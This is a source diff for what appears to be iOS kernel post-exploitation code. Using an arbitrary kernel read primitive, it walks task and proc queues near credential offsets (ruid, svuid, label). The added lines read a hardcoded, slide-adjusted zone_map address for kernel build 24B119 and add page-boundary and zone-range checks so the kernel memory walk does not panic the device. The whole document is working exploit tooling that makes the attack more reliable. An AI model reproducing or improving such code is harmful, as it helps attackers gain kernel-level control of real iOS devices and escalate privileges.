@@ -33,13 +33,26 @@ static const uint64_t kCredRuid      = 0x1c;
 static const uint64_t kCredSvuid     = 0x20;
 static const uint64_t kCredLabel     = 0x78;
 
+// iOS arm64 uses 16 KiB pages. A read that crosses a page boundary into an
+// unmapped neighbour faults inside the kernel -> panic, so never cross one.
+static const size_t kPageSpan = 0x4000;
+static uint64_t gZoneMapMin = 0;
+static uint64_t gZoneMapMax = 0;
+
 static BOOL IsKernelPointer(uint64_t value)
 {
     return value >= 0xffff000000000000ULL;
 }
 
+static BOOL InZoneRange(uint64_t value)
+{
+    return gZoneMapMin != 0 && value >= gZoneMapMin && value < gZoneMapMax;
+}
+
 static BOOL KReadAt(uint64_t address, void *output, size_t size)
 {
+    if (size == 0) return YES;
+    if ((address & (kPageSpan - 1)) + size > kPageSpan) return NO;
     return krw_kreadbuf(address, output, size) == KRWStatusOK;
 }
 
@@ -69,6 +82,9 @@ static BOOL KReadSpan(uint64_t address, uint8_t *output, size_t size)
 
 static size_t KReadObjectPartial(uint64_t address, uint8_t *output, size_t max)
 {
+    // Stop at the end of the object's page: the next page may be unmapped.
+    size_t room = kPageSpan - (size_t)(address & (kPageSpan - 1));
+    if (max > room) max = room;
     size_t got = 0;
     while (got < max) {
         size_t chunk = max - got;
@@ -87,6 +103,7 @@ static int KQueueCount(uint64_t head, uint64_t *firstNode)
     uint64_t next = 0, prev = 0;
     if (!KRead64(head, &next) || !KRead64(head + 8, &prev)) return -1;
     if (!IsKernelPointer(next) || !IsKernelPointer(prev)) return -1;
+    if (gZoneMapMin && (!InZoneRange(next) || !InZoneRange(prev))) return -1;
     if (next == head || prev == head) return -1;
     uint64_t chk = 0;
     if (!KRead64(next + 8, &chk) || chk != head) return -1;
@@ -100,6 +117,7 @@ static int KQueueCount(uint64_t head, uint64_t *firstNode)
         if (!KRead64(cur, &nx) || !KRead64(cur + 8, &pv)) return -1;
         if (pv != previous) return -1;
         if (!IsKernelPointer(nx)) return -1;
+        if (gZoneMapMin && nx != head && !InZoneRange(nx)) return -1;
         n++;
         previous = cur;
         if (nx == head) break;
@@ -576,6 +594,20 @@ static NSString *SystemValue(const char *name)
         emit([NSString stringWithFormat:@"kernel base=%#llx slide=%#llx",
               info.kernelBase, slide]);
 
+        // Zone map range from zone_info.zi_map_range (static address derived
+        // from the 24B119 kernelcache; proven by the 24 GiB read). One 16-byte
+        // read; used to keep candidate pointer dereferences inside the zone map.
+        {
+            const uint64_t kStaticZoneMapRange = 0xfffffff007bcb090ULL;
+            uint64_t zmAddr = kStaticZoneMapRange + slide;
+            uint64_t zmin = 0, zmax = 0;
+            if (KRead64(zmAddr, &zmin) && KRead64(zmAddr + 8, &zmax) &&
+                IsKernelPointer(zmin) && zmax > zmin) {
+                gZoneMapMin = zmin;
+                gZoneMapMax = zmax;
+            }
+        }
+
         BOOL bulk = (krw_kread_bulk_session_begin() == KRWStatusOK);
         emit(bulk ? @"read mode: acknowledged bulk cache"
                   : @"read mode: sealed single reads (slow)");
@@ -709,6 +741,10 @@ static NSString *SystemValue(const char *name)
                     memcpy(&nx, taskBuf + off, 8);
                     memcpy(&pv, taskBuf + off + 8, 8);
                     if (!IsKernelPointer(nx) || !IsKernelPointer(pv)) continue;
+                    // Queue nodes are zone objects; never probe a pointer outside
+                    // the zone map (an unmapped page would fault the kernel).
+                    if (gZoneMapMin && (!InZoneRange(nx) || !InZoneRange(pv)))
+                        continue;
                     uint64_t head = ownTask + (uint64_t)off;
                     if (nx == head || pv == head) continue;
                     uint64_t chk = 0;
@@ -761,6 +797,7 @@ static NSString *SystemValue(const char *name)
                             uint64_t p = 0;
                             if (!KRead64(node + (uint64_t)d, &p) ||
                                 !IsKernelPointer(p)) continue;
+                            if (gZoneMapMin && !InZoneRange(p)) continue;
                             if (p == ownTask || p == ownProc) continue;
                             uint8_t pbuf[0x48];
                             if (!KReadSpan(p, pbuf, sizeof(pbuf))) continue;
@@ -789,6 +826,7 @@ static NSString *SystemValue(const char *name)
                         }
                         uint64_t nx = 0;
                         if (!KRead64(node, &nx) || nx == head) break;
+                        if (gZoneMapMin && !InZoneRange(nx)) break;
                         node = nx;
                     }
                     if (qc[pick].n > 8) {
